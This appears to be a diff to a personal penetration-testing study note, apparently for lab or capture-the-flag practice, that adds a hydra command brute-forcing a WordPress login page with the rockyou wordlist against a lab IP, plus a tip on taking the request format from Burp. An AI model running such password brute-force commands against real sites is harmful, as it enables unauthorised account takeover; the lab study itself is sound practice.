@@ -112,8 +112,19 @@ difficulty: medium
 >   blog.inlanefreight.local http-post-form \
 >   "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In:The password for username"
 > ```
-
+>
 ---
+
+>[!WARNING] Get WordPress login Blueprint from burpe and alwys use the S  and -F get ur curl blueprint from burp
+
+```
+# use this as a hashmap to remeber 
+ hydra -l c0ldd -P /usr/share/wordlists/rockyou.txt \
+   192.168.244.239 http-post-form \
+  "/wp-login.php:log=^USER^&pwd=^PASS^&wp-submit=Log+In&redirect_to=%2Fwp-admin%2F&testcookie=1:S=Location" -F -t 64
+```
+
+
 
 ## 💻 Code Execution Techniques
 
